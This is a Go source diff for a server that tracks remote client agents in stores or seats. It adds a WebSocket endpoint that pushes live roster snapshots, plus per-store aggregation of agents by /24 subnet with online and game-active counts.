@@ -1949,18 +2211,428 @@ func streamSegsJSON(segs []*StreamSeg) []map[string]interface{} {
 	return out
 }
 
+func rosterNotify() {
+	rosterWakeMu.Lock()
+	rosterVer++
+	close(rosterWake)
+	rosterWake = make(chan struct{})
+	rosterWakeMu.Unlock()
+}
+
+func rosterWakeChan() (uint64, <-chan struct{}) {
+	rosterWakeMu.Lock()
+	v := rosterVer
+	c := rosterWake
+	rosterWakeMu.Unlock()
+	return v, c
+}
+
+func reloadWinhips(force bool) bool {
+	if winhipsPath == "" {
+		return false
+	}
+	fi, err := os.Stat(winhipsPath)
+	if err != nil {
+		return false
+	}
+	winhipsMu.RLock()
+	same := !force && fi.ModTime().Equal(winhipsMod) && fi.Size() == winhipsSize && len(winhipsRaw) > 0
+	winhipsMu.RUnlock()
+	if same {
+		return false
+	}
+	b, err := os.ReadFile(winhipsPath)
+	if err != nil || len(b) == 0 || !json.Valid(b) {
+		return false
+	}
+	winhipsMu.Lock()
+	winhipsRaw = json.RawMessage(b)
+	winhipsMod = fi.ModTime()
+	winhipsSize = fi.Size()
+	winhipsMu.Unlock()
+	return true
+}
+
+func getWinhipsRaw() json.RawMessage {
+	winhipsMu.RLock()
+	defer winhipsMu.RUnlock()
+	if len(winhipsRaw) == 0 {
+		return json.RawMessage(`{"clients":[],"updated_at":0}`)
+	}
+	return winhipsRaw
+}
+
+func handleAdminRosterNotify(w http.ResponseWriter, r *http.Request) {
+	if r.Method != http.MethodPost && r.Method != http.MethodGet {
+		http.Error(w, "method not allowed", http.StatusMethodNotAllowed)
+		return
+	}
+	reloadWinhips(true)
+	rosterNotify()
+	ver, _ := rosterWakeChan()
+	writeJSON(w, 200, map[string]interface{}{"ok": true, "ver": ver})
+}
+
+func buildRosterEventJSON(ver uint64) ([]byte, error) {
+	ags, total := snapshotAgents(true)
+	stores := snapshotStores()
+	wh := getWinhipsRaw()
+	return json.Marshal(map[string]interface{}{
+		"type":         "snapshot",
+		"ver":          ver,
+		"ts":           time.Now().Unix(),
+		"total_agents": total,
+		"agents":       adminAgentViews(ags),
+		"winhips":      wh,
+		"stores":       stores,
+	})
+}
+
+// handleAdminWSEvents pushes live roster snapshots (online agents + winhips_clients + stores)
+// over WebSocket whenever agent presence/game state or winhips_clients.json changes.
+func handleAdminWSEvents(w http.ResponseWriter, r *http.Request) {
+	if r.Method != http.MethodGet {
+		http.Error(w, "method not allowed", http.StatusMethodNotAllowed)
+		return
+	}
+	conn, err := upgrader.Upgrade(w, r, nil)
+	if err != nil {
+		logPrintf("wsevents upgrade: %v", err)
+		return
+	}
+	defer conn.Close()
+
+	const (
+		writeWait  = 10 * time.Second
+		pongWait   = 60 * time.Second
+		pingPeriod = 30 * time.Second
+	)
+	_ = conn.SetReadDeadline(time.Now().Add(pongWait))
+	conn.SetPongHandler(func(string) error {
+		_ = conn.SetReadDeadline(time.Now().Add(pongWait))
+		return nil
+	})
+	pingDone := make(chan struct{})
+	defer close(pingDone)
+	var writeMu sync.Mutex
+	writeLocked := func(fn func() error) error {
+		writeMu.Lock()
+		defer writeMu.Unlock()
+		return fn()
+	}
+	go func() {
+		t := time.NewTicker(pingPeriod)
+		defer t.Stop()
+		for {
+			select {
+			case <-t.C:
+				_ = writeLocked(func() error {
+					return conn.WriteControl(websocket.PingMessage, []byte{}, time.Now().Add(writeWait))
+				})
+			case <-pingDone:
+				return
+			}
+		}
+	}()
+
+	dead := make(chan struct{})
+	go func() {
+		defer close(dead)
+		for {
+			if _, _, err := conn.ReadMessage(); err != nil {
+				return
+			}
+		}
+	}()
+
+	sendText := func(b []byte) bool {
+		err := writeLocked(func() error {
+			_ = conn.SetWriteDeadline(time.Now().Add(writeWait))
+			return conn.WriteMessage(websocket.TextMessage, b)
+		})
+		return err == nil
+	}
+
+	ver, wc := rosterWakeChan()
+	lastSentVer := ver
+	if b, err := buildRosterEventJSON(ver); err == nil {
+		if !sendText(b) {
+			return
+		}
+	}
+
+	for {
+		select {
+		case <-dead:
+			return
+		case <-wc:
+			select {
+			case <-dead:
+				return
+			case <-time.After(200 * time.Millisecond):
+			}
+			ver, wc = rosterWakeChan()
+			if ver != lastSentVer {
+				b, err := buildRosterEventJSON(ver)
+				if err != nil {
+					continue
+				}
+				if !sendText(b) {
+					return
+				}
+				lastSentVer = ver
+			}
+		case <-time.After(15 * time.Second):
+			softOfflineHTTP(90 * time.Second)
+			curVer, nextWc := rosterWakeChan()
+			wc = nextWc
+			if curVer != lastSentVer {
+				b, err := buildRosterEventJSON(curVer)
+				if err != nil {
+					continue
+				}
+				if !sendText(b) {
+					return
+				}
+				lastSentVer = curVer
+			} else {
+				tick, _ := json.Marshal(map[string]interface{}{
+					"type": "tick",
+					"ver":  curVer,
+					"ts":   time.Now().Unix(),
+				})
+				if !sendText(tick) {
+					return
+				}
+			}
+		}
+	}
+}
+
 func softOfflineHTTP(idle time.Duration) {
 	now := time.Now().UTC()
+	changed := false
 	agentsMu.Lock()
-	defer agentsMu.Unlock()
 	for _, a := range agents {
 		if a.Transport == "http" && a.Online && now.Sub(a.LastSeen) > idle {
 			a.Online = false
+			changed = true
 		}
-		if a.Transport == "wss" && a.conn == nil {
+		if a.Transport == "wss" && a.conn == nil && a.Online {
 			a.Online = false
+			changed = true
 		}
 	}
+	agentsMu.Unlock()
+	if changed {
+		rosterNotify()
+	}
+}
+
+type storeAgg struct {
+	Family       string   `json:"family"`
+	Name         string   `json:"name"`
+	Server       string   `json:"server"`
+	Seq          string   `json:"seq"`
+	Subnet       string   `json:"subnet,omitempty"`
+	Total        int      `json:"total"`
+	Online       int      `json:"online"`
+	OurTotal     int      `json:"our_total"`
+	OurOnline    int      `json:"our_online"`
+	OurGame      int      `json:"our_game"`
+	BrokerTotal  int      `json:"broker_total"`
+	BrokerOnline int      `json:"broker_online"`
+	Seats        []string `json:"seats,omitempty"`
+}
+
+func extractSubnet24(ip string) string {
+	s := strings.TrimSpace(ip)
+	if s == "" {
+		return ""
+	}
+	if host, _, err := net.SplitHostPort(s); err == nil {
+		s = host
+	}
+	if strings.HasPrefix(s, "127.") || s == "0.0.0.0" || s == "::1" || strings.EqualFold(s, "localhost") {
+		return ""
+	}
+	parts := strings.Split(s, ".")
+	if len(parts) != 4 {
+		return ""
+	}
+	for _, p := range parts {
+		n, err := strconv.Atoi(p)
+		if err != nil || n < 0 || n > 255 {
+			return ""
+		}
+	}
+	return parts[0] + "." + parts[1] + "." + parts[2]
+}
+
+func agentSubnet24(a *Agent) string {
+	if a == nil {
+		return ""
+	}
+	if sub := extractSubnet24(a.StoreServer); sub != "" {
+		return sub
+	}
+	if sub := extractSubnet24(a.RemoteAddr); sub != "" {
+		return sub
+	}
+	for _, ip := range a.IPs {
+		if sub := extractSubnet24(ip); sub != "" {
+			return sub
+		}
+	}
+	return ""
+}
+
+// loadStoreNames reads optional subnet→store-name override from store_names.json (cwd).
+func loadStoreNames() map[string]string {
+	out := map[string]string{}
+	b, err := os.ReadFile("store_names.json")
+	if err != nil {
+		return out
+	}
+	_ = json.Unmarshal(b, &out)
+	return out
+}
+
+func snapshotStores() []*storeAgg {
+	agentsMu.RLock()
+	m := map[string]*storeAgg{}
+	subnetToKey := map[string]string{}
+	unknown := &storeAgg{Name: "(미상)"}
+
+	// Pass 1: register explicitly named/server-tagged stores and their /24 subnet index.
+	for _, a := range agents {
+		key := firstNonEmpty(a.StoreServer, a.StoreName)
+		if key == "" {
+			continue
+		}
+		agg := m[key]
+		if agg == nil {
+			agg = &storeAgg{
+				Family: a.StoreFamily,
+				Name:   a.StoreName,
+				Server: a.StoreServer,
+				Seq:    a.StoreSeq,
+				Subnet: agentSubnet24(a),
+			}
+			m[key] = agg
+		}
+		if agg.Name == "" && a.StoreName != "" {
+			agg.Name = a.StoreName
+		}
+		if agg.Family == "" && a.StoreFamily != "" {
+			agg.Family = a.StoreFamily
+		}
+		if agg.Server == "" && a.StoreServer != "" {
+			agg.Server = a.StoreServer
+		}
+		if agg.Seq == "" && a.StoreSeq != "" {
+			agg.Seq = a.StoreSeq
+		}
+		sub := agentSubnet24(a)
+		if agg.Subnet == "" && sub != "" {
+			agg.Subnet = sub
+		}
+		if sub != "" {
+			if _, exists := subnetToKey[sub]; !exists {
+				subnetToKey[sub] = key
+			}
+		}
+	}
+
+	// Pass 2: assign every agent to its store, matching /24 store, fallback /24 bucket, or (미상).
+	for _, a := range agents {
+		var agg *storeAgg
+		key := firstNonEmpty(a.StoreServer, a.StoreName)
+		sub := agentSubnet24(a)
+		if key != "" {
+			agg = m[key]
+		} else if sub != "" {
+			if mappedKey, ok := subnetToKey[sub]; ok {
+				agg = m[mappedKey]
+			} else {
+				netKey := "net:" + sub
+				agg = m[netKey]
+				if agg == nil {
+					agg = &storeAgg{
+						Name:   sub + ".0/24",
+						Subnet: sub,
+					}
+					m[netKey] = agg
+				}
+			}
+		}
+		if agg == nil {
+			agg = unknown
+		}
+		agg.Total++
+		if a.Online {
+			agg.Online++
+		}
+		if strings.HasPrefix(a.ID, "agent-") {
+			agg.OurTotal++
+			if a.Online {
+				agg.OurOnline++
+				if a.GameActive {
+					agg.OurGame++
+				}
+			}
+		} else if strings.HasPrefix(a.ID, "onpxe-") {
+			agg.BrokerTotal++
+			if a.Online {
+				agg.BrokerOnline++
+			}
+		}
+		if len(agg.Seats) < 200 {
+			agg.Seats = append(agg.Seats, a.Hostname)
+		}
+	}
+	agentsMu.RUnlock()
+
+	names := loadStoreNames()
+	out := make([]*storeAgg, 0, len(m)+1)
+	for _, v := range m {
+		if v.Subnet != "" {
+			if nm := names[v.Subnet]; nm != "" && (v.Name == "" || strings.HasSuffix(v.Name, ".0/24")) {
+				v.Name = nm
+			}
+		}
+		out = append(out, v)
+	}
+	if unknown.Total > 0 {
+		out = append(out, unknown)
+	}
+	sort.Slice(out, func(i, j int) bool {
+		iu := out[i].Name == "(미상)"
+		ju := out[j].Name == "(미상)"
+		if iu != ju {
+			return !iu
+		}
+		if out[i].OurOnline != out[j].OurOnline {
+			return out[i].OurOnline > out[j].OurOnline
+		}
+		if out[i].OurTotal != out[j].OurTotal {
+			return out[i].OurTotal > out[j].OurTotal
+		}
+		if out[i].Online != out[j].Online {
+			return out[i].Online > out[j].Online
+		}
+		if out[i].Total != out[j].Total {
+			return out[i].Total > out[j].Total
+		}
+		return out[i].Name < out[j].Name
+	})
+	return out
+}
+
+// handleAdminStores — 매장별 좌석 집계 (매장명/서버IP 기준)
+func handleAdminStores(w http.ResponseWriter, r *http.Request) {
+	out := snapshotStores()
+	writeJSON(w, 200, map[string]interface{}{"stores": out, "count": len(out)})
 }
 
 func handleAdminCmd(w http.ResponseWriter, r *http.Request) {
@@ -2374,6 +3046,9 @@ func saveState() {
 		ps.Agents = append(ps.Agents, persistAgent{
 			ID: a.ID, StableID: a.StableID, Hostname: a.Hostname, Username: a.Username,
 			OS: a.OS, Arch: a.Arch, PID: a.PID, Version: a.Version, Transport: a.Transport,
+			RemoteAddr: a.RemoteAddr, IPs: a.IPs,
+			StoreFamily: a.StoreFamily, StoreName: a.StoreName, StoreServer: a.StoreServer,
+			StoreSeq: a.StoreSeq, StoreRunPath: a.StoreRunPath,
 			FirstSeen: a.FirstSeen, LastSeen: a.LastSeen,
 		})
 	}
@@ -2423,6 +3098,9 @@ func loadState() {
 		agents[pa.ID] = &Agent{
 			ID: pa.ID, StableID: pa.StableID, Hostname: pa.Hostname, Username: pa.Username,
 			OS: pa.OS, Arch: pa.Arch, PID: pa.PID, Version: pa.Version, Transport: pa.Transport,
+			RemoteAddr: pa.RemoteAddr, IPs: pa.IPs,
+			StoreFamily: pa.StoreFamily, StoreName: pa.StoreName, StoreServer: pa.StoreServer,
+			StoreSeq: pa.StoreSeq, StoreRunPath: pa.StoreRunPath,
 			FirstSeen: pa.FirstSeen, LastSeen: pa.LastSeen, Online: false,
 		}
 	}
@@ -2829,4 +3507,3 @@ func wsReadMsg(conn *websocket.Conn, dst *map[string]interface{}) error {
 func bytesTrimSpace(b []byte) []byte {
 	return []byte(strings.TrimSpace(string(b)))
 }
-
